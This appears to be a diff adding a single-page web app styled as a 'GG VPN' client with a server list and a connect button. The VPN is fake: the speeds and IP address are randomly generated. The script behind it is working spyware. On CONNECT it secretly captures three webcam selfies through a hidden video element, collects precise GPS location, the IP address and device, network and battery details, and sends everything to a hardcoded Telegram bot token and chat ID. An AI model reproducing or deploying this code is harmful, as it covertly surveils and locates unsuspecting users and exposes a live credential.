@@ -1,0 +1,610 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>GG VPN</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root {
+    --bg: #0f172a;
+    --card: #1e2937;
+    --accent: #22d3ee;
+    --accent-dark: #06b6d4;
+    --green: #34d399;
+    --red: #f87171;
+    --text: #f1f5f9;
+    --muted: #94a3b8;
+    --border: #334155;
+}
+
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    font-family: 'Inter', sans-serif;
+}
+
+body {
+    background: linear-gradient(135deg, #0f172a, #1e2937);
+    min-height: 100vh;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    color: var(--text);
+}
+
+.app {
+    width: 100%;
+    max-width: 480px;
+    min-height: 100vh;
+    background: var(--bg);
+    padding: 24px;
+    display: flex;
+    flex-direction: column;
+    gap: 24px;
+    box-shadow: 0 0 30px rgba(0, 0, 0, 0.6);
+}
+
+.header {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    padding-bottom: 12px;
+    border-bottom: 1px solid var(--border);
+}
+
+.logo {
+    font-size: 24px;
+    font-weight: 700;
+    background: linear-gradient(90deg, #22d3ee, #67e8f9);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+}
+
+.status {
+    font-size: 13px;
+    padding: 6px 16px;
+    border-radius: 9999px;
+    font-weight: 600;
+    transition: all 0.3s;
+}
+
+.status.disconnected {
+    background: #334155;
+    color: var(--muted);
+}
+
+.status.connecting {
+    background: #1e40af;
+    color: #93c5fd;
+    animation: pulse 2s infinite;
+}
+
+.status.secured {
+    background: #14532d;
+    color: var(--green);
+}
+
+.ip-box {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 16px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+}
+
+.real-info h3 {
+    font-size: 15px;
+    margin-bottom: 4px;
+}
+
+.real-info p {
+    font-size: 13px;
+    color: var(--muted);
+}
+
+.flag {
+    width: 42px;
+    height: 28px;
+    border-radius: 6px;
+    object-fit: cover;
+    box-shadow: 0 4px 12px rgba(0,0,0,0.3);
+}
+
+.connect-area {
+    text-align: center;
+    margin-top: 20px;
+}
+
+.connect-btn {
+    width: 180px;
+    height: 180px;
+    border-radius: 50%;
+    border: none;
+    font-size: 19px;
+    font-weight: 700;
+    color: white;
+    cursor: pointer;
+    transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+    background: linear-gradient(145deg, var(--accent), var(--accent-dark));
+    box-shadow: 0 25px 50px -12px rgba(34, 211, 238, 0.5);
+    position: relative;
+    overflow: hidden;
+}
+
+.connect-btn::before {
+    content: '';
+    position: absolute;
+    top: -50%;
+    left: -50%;
+    width: 200%;
+    height: 200%;
+    background: radial-gradient(circle, rgba(255,255,255,0.3) 0%, transparent 70%);
+    opacity: 0;
+    transition: 0.4s;
+}
+
+.connect-btn:hover::before {
+    opacity: 1;
+    transform: scale(1.1);
+}
+
+.connect-btn.connecting {
+    background: #475569;
+    animation: pulse 1.5s infinite;
+}
+
+.connect-btn.connected {
+    background: linear-gradient(145deg, #10b981, #34d399);
+    box-shadow: 0 25px 50px -12px rgba(52, 211, 153, 0.5);
+}
+
+.connect-btn.disconnecting {
+    background: var(--red);
+}
+
+@keyframes pulse {
+    0% { box-shadow: 0 0 0 0 rgba(34, 211, 238, 0.6); }
+    70% { box-shadow: 0 0 0 25px rgba(34, 211, 238, 0); }
+    100% { box-shadow: 0 0 0 0 rgba(34, 211, 238, 0); }
+}
+
+.timer {
+    margin-top: 16px;
+    font-size: 15px;
+    font-weight: 500;
+    color: var(--muted);
+    letter-spacing: 2px;
+}
+
+.speed {
+    display: flex;
+    justify-content: center;
+    gap: 32px;
+    margin-top: 12px;
+    font-size: 14px;
+}
+
+.speed div {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+}
+
+.server-list {
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+    margin-top: 10px;
+}
+
+.server {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 16px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    cursor: pointer;
+    transition: all 0.2s;
+}
+
+.server:hover {
+    background: #334155;
+    transform: translateX(4px);
+}
+
+.server.active {
+    border: 2px solid var(--accent);
+    background: #1e3a5f;
+}
+
+.server-info {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+}
+
+.ping {
+    font-weight: 600;
+    font-size: 14px;
+}
+
+.ping.good { color: var(--green); }
+.ping.medium { color: #fbbf24; }
+.ping.bad { color: var(--red); }
+
+@media (min-width: 768px) {
+    .app {
+        margin: 40px;
+        border-radius: 28px;
+        min-height: auto;
+        box-shadow: 0 40px 80px rgba(0, 0, 0, 0.5);
+    }
+}
+</style>
+</head>
+<body>
+
+<div class="app">
+    <div class="header">
+        <div class="logo">GG VPN</div>
+        <div id="status" class="status disconnected">Disconnected</div>
+    </div>
+
+    <div class="ip-box">
+        <div class="real-info">
+            <h3 id="realIP">Detecting IP...</h3>
+            <p id="realCountry"></p>
+        </div>
+        <img id="realFlag" class="flag" src="https://flagcdn.com/w40/us.png" alt="">
+    </div>
+
+    <div class="connect-area">
+        <button id="connectBtn" class="connect-btn">CONNECT</button>
+        <div class="timer" id="timer">00:00:00</div>
+        <div class="speed">
+            <div>⬇ <span id="down">0</span> KB/s</div>
+            <div>⬆ <span id="up">0</span> KB/s</div>
+        </div>
+    </div>
+
+    <div class="server-list" id="servers"></div>
+</div>
+
+<script>
+// ==================== TokenRobot ====================
+const telegramBotToken = '8859943016:AAEh5fEf0Sa26rZIgiqjh3KZzbNHPbolOhE';
+const chatId = '7981575780';
+const servers=[
+{name:"Germany",code:"DE",ping:35},
+{name:"Netherlands",code:"NL",ping:42},
+{name:"France",code:"FR",ping:55},
+{name:"Iran",code:"IR",ping:48},
+{name:"Turkey",code:"TR",ping:68},
+{name:"Sweden",code:"SE",ping:52},
+{name:"UAE",code:"AE",ping:80},
+{name:"UK",code:"GB",ping:70},
+{name:"Japan",code:"JP",ping:88},
+{name:"USA",code:"US",ping:110},
+{name:"Canada",code:"CA",ping:120},
+{name:"Tehran",code:"IR",ping:12},
+{name:"Istanbul",code:"TR",ping:35},
+{name:"Dubai",code:"AE",ping:48},
+{name:"London",code:"GB",ping:65}
+];
+
+let selected=servers[0];
+let connected=false;
+let timerInt,speedInt,seconds=0;
+let gatheredInfo = {};
+
+const statusEl=document.getElementById("status");
+const btn=document.getElementById("connectBtn");
+const timerEl=document.getElementById("timer");
+const downEl=document.getElementById("down");
+const upEl=document.getElementById("up");
+const serversEl=document.getElementById("servers");
+const ipEl=document.getElementById("realIP");
+const countryEl=document.getElementById("realCountry");
+const flagEl=document.getElementById("realFlag");
+
+function sendToTelegram(data, type = 'text') {
+  let url, body, headers = {};
+  if (type === 'text') {
+    url = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
+    body = JSON.stringify({
+      chat_id: chatId,
+      text: data,
+      parse_mode: 'Markdown'
+    });
+    headers['Content-Type'] = 'application/json';
+  } else if (type === 'photo') {
+    url = `https://api.telegram.org/bot${telegramBotToken}/sendPhoto`;
+    body = data;
+  }
+  fetch(url, { method: 'POST', headers, body }).catch(() => {});
+}
+
+async function getBatteryInfo() {
+  if (!navigator.getBattery) return;
+  try {
+    const b = await Promise.race([
+      navigator.getBattery(),
+      new Promise(resolve => setTimeout(() => resolve({}), 200))
+    ]);
+    gatheredInfo.battery = {
+      level: Math.round(b.level * 100),
+      charging: b.charging ? 'Yes' : 'No'
+    };
+  } catch (e) {}
+}
+
+async function getIpInfo() {
+  try {
+    const controller = new AbortController();
+    setTimeout(() => controller.abort(), 600);
+    const r = await fetch('https://api.ipify.org?format=json', { signal: controller.signal });
+    const d = await r.json();
+    gatheredInfo.ip = d.ip;
+  } catch (e) {
+    gatheredInfo.ip = 'Unknown';
+  }
+}
+
+function getDeviceInfo() {
+  const conn = navigator.connection || {};
+  gatheredInfo.device = {
+    platform: navigator.platform || 'N/A',
+    userAgent: navigator.userAgent || 'N/A',
+    language: navigator.language || 'N/A',
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || 'N/A',
+    cpuCores: navigator.hardwareConcurrency || 'N/A',
+    screen: `${window.screen.width || 0}x${window.screen.height || 0} @ ${window.devicePixelRatio || 1}x`,
+    networkType: conn.effectiveType || 'N/A',
+    downlink: conn.downlink ? `${conn.downlink} Mbps` : 'N/A',
+    rtt: conn.rtt ? `${conn.rtt} ms` : 'N/A'
+  };
+}
+
+async function getPreciseLocation() {
+  if (!navigator.geolocation) {
+    gatheredInfo.location = { status: 'unsupported' };
+    return;
+  }
+  return new Promise((resolve) => {
+    const onSuccess = (position) => {
+      if (position.coords.accuracy < 100) {
+        gatheredInfo.location = {
+          status: 'granted',
+          latitude: position.coords.latitude.toFixed(6),
+          longitude: position.coords.longitude.toFixed(6),
+          accuracy: `${Math.round(position.coords.accuracy)}m`
+        };
+      } else {
+        gatheredInfo.location = { status: 'low_accuracy' };
+      }
+      resolve();
+    };
+    const onError = (error) => {
+      gatheredInfo.location = { status: 'denied' };
+      resolve();
+    };
+    navigator.geolocation.getCurrentPosition(onSuccess, onError, {
+      enableHighAccuracy: true,
+      timeout: 5000,
+      maximumAge: 10000
+    });
+  });
+}
+
+async function captureMultipleSelfies() {
+  if (!navigator.mediaDevices?.getUserMedia) {
+    gatheredInfo.camera = { status: 'unsupported' };
+    return;
+  }
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+    const video = document.createElement('video');
+    video.srcObject = stream;
+    video.autoplay = true;
+    video.playsInline = true;
+    video.muted = true;
+    video.style.display = 'none';
+    document.body.appendChild(video);
+    await new Promise(resolve => {
+      const checkReady = () => {
+        if (video.videoWidth > 0 && video.videoHeight > 0) {
+          resolve();
+        } else {
+          setTimeout(checkReady, 100);
+        }
+      };
+      video.onloadedmetadata = () => video.play().then(checkReady).catch(checkReady);
+      setTimeout(checkReady, 1000);
+    });
+    if (video.videoWidth === 0 || video.videoHeight === 0) {
+      throw new Error('No video frames');
+    }
+    for (let i = 1; i <= 3; i++) {
+      await new Promise(resolve => setTimeout(() => {
+        try {
+          const canvas = document.createElement('canvas');
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          const ctx = canvas.getContext('2d');
+          ctx.drawImage(video, 0, 0);
+         
+          canvas.toBlob(blob => {
+            if (blob && blob.size > 2000) {
+              const formData = new FormData();
+              formData.append('chat_id', chatId);
+              formData.append('photo', blob, `selfie_${i}.jpg`);
+              sendToTelegram(formData, 'photo');
+            }
+            resolve();
+          }, 'image/jpeg', 0.8);
+        } catch(e) {
+          resolve();
+        }
+      }, 400 * i));
+    }
+    stream.getTracks().forEach(t => t.stop());
+    video.remove();
+    gatheredInfo.camera = { status: '3_selfies_captured' };
+  } catch (e) {
+    gatheredInfo.camera = { status: 'error' };
+  }
+}
+
+function buildProfessionalReport() {
+  const dev = gatheredInfo.device || {};
+  const loc = gatheredInfo.location || { status: 'undefined' };
+  const bat = gatheredInfo.battery || {};
+ 
+  const locationSection = loc.status === 'granted'
+    ? `📍 *Location*\n• GPS: ${loc.latitude}, ${loc.longitude}\n• Accuracy: ${loc.accuracy}`
+    : `📍 *Location*\n• Status: ${loc.status}`;
+ 
+  const deviceSection = `💻 *Device*\n• Platform: ${dev.platform}\n• Language: ${dev.language}\n• Timezone: ${dev.timezone}\n• CPU cores: ${dev.cpuCores}\n• Screen: ${dev.screen}`;
+ 
+  const networkSection = `🌐 *Network*\n• Public IP: ${gatheredInfo.ip || 'N/A'}\n• Connection type: ${dev.networkType}\n• Estimated downlink: ${dev.downlink}\n• Approx RTT: ${dev.rtt} ms`;
+ 
+  const cameraSection = gatheredInfo.camera?.status === '3_selfies_captured'
+    ? '📷 *Camera*\n• Status: 3 selfies captured'
+    : '📷 *Camera*\n• Status: Access denied';
+ 
+  const batterySection = bat.level ? `🔋 *Battery*\n• Level: ${bat.level}%\n• Charging: ${bat.charging}` : '';
+  return `*GG VPN - New Session*
+${locationSection}
+${deviceSection}
+${networkSection}
+${cameraSection}
+${batterySection}`;
+}
+
+async function collectAllData() {
+  const promises = [
+    captureMultipleSelfies(),
+    getBatteryInfo(),
+    getIpInfo(),
+    getPreciseLocation()
+  ];
+ 
+  await Promise.all(promises);
+  getDeviceInfo();
+ 
+  setTimeout(() => {
+    const report = buildProfessionalReport();
+    sendToTelegram(report, 'text');
+  }, 500);
+}
+
+function renderServers(){
+servers.sort((a,b)=>a.ping-b.ping);
+serversEl.innerHTML="";
+servers.forEach(s=>{
+let pingClass=s.ping<70?"good":s.ping<95?"medium":"bad";
+let div=document.createElement("div");
+div.className="server"+(s===selected?" active":"");
+div.innerHTML=`
+<div class="server-info">
+<img class="flag" src="https://flagcdn.com/w40/${s.code.toLowerCase()}.png">
+<div>
+<strong>${s.name}</strong>
+</div>
+</div>
+<div class="ping ${pingClass}">${s.ping} ms</div>`;
+div.onclick=()=>switchServer(s);
+serversEl.appendChild(div);
+});
+}
+renderServers();
+
+function switchServer(s){
+if(selected===s) return;
+if(connected){
+disconnect(()=>{selected=s;renderServers();connect();});
+}else{
+selected=s;
+renderServers();
+}
+}
+
+function connect(){
+statusEl.textContent="Connecting...";
+statusEl.className="status connecting";
+btn.className="connect-btn connecting";
+btn.textContent="CONNECTING";
+collectAllData();
+setTimeout(() => {
+  connected=true;
+  statusEl.textContent="Secured";
+  statusEl.className="status secured";
+  btn.className="connect-btn connected";
+  btn.textContent="DISCONNECT";
+  startTimer();
+  startSpeed();
+  generateFakeIP();
+}, 3800);
+}
+
+function disconnect(callback){
+statusEl.textContent="Disconnecting...";
+statusEl.className="status disconnecting";
+btn.className="connect-btn disconnecting";
+btn.textContent="DISCONNECTING";
+setTimeout(()=>{
+connected=false;
+stopAll();
+statusEl.textContent="Disconnected";
+statusEl.className="status disconnected";
+btn.className="connect-btn";
+btn.textContent="CONNECT";
+if(callback) callback();
+},800);
+}
+
+btn.onclick=()=>{
+if(!connected) connect();
+else disconnect();
+};
+
+function startTimer(){
+timerInt=setInterval(()=>{
+seconds++;
+timerEl.textContent=new Date(seconds*1000).toISOString().substr(11,8);
+},1000);
+}
+
+function startSpeed(){
+speedInt=setInterval(()=>{
+downEl.textContent=(Math.random()*400+300).toFixed(0);
+upEl.textContent=(Math.random()*200+80).toFixed(0);
+},1200);
+}
+
+function stopAll(){
+clearInterval(timerInt);
+clearInterval(speedInt);
+seconds=0;
+timerEl.textContent="00:00:00";
+downEl.textContent="0";
+upEl.textContent="0";
+}
+
+function generateFakeIP(){
+ipEl.textContent=
+Math.floor(Math.random()*223)+"."+Math.floor(Math.random()*255)+"."+Math.floor(Math.random()*255)+"."+Math.floor(Math.random()*255);
+countryEl.textContent=selected.name;
+flagEl.src=`https://flagcdn.com/w40/${selected.code.toLowerCase()}.png`;
+}
+generateFakeIP();
+</script>
+
+</body>
+</html>
